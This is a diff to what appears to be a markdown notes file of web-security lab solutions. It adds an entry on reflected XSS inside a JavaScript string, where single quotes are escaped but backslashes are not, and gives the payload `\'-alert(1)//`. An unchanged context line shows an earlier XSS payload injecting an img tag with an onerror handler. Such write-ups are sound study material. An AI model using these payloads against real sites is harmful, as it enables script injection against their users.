@@ -806,6 +806,17 @@ product?productId=1&storeId="></select><img%20src=1%20onerror=alert(1)>
 
 ---
 
+### Reflected XSS into a JavaScript string with angle brackets and double quotes HTML-encoded and single quotes escaped
+
+**Methodology:** Input is reflected in a JS string; single quotes are backslash-escaped but backslashes aren't. Send `\'` so the escaping backslash is itself escaped, leaving your quote free to break out of the string.
+
+**Payload(s):**
+```
+\'-alert(1)//
+```
+
+---
+
 ## Server-side template injection
 
 ### Basic server-side template injection (code context)
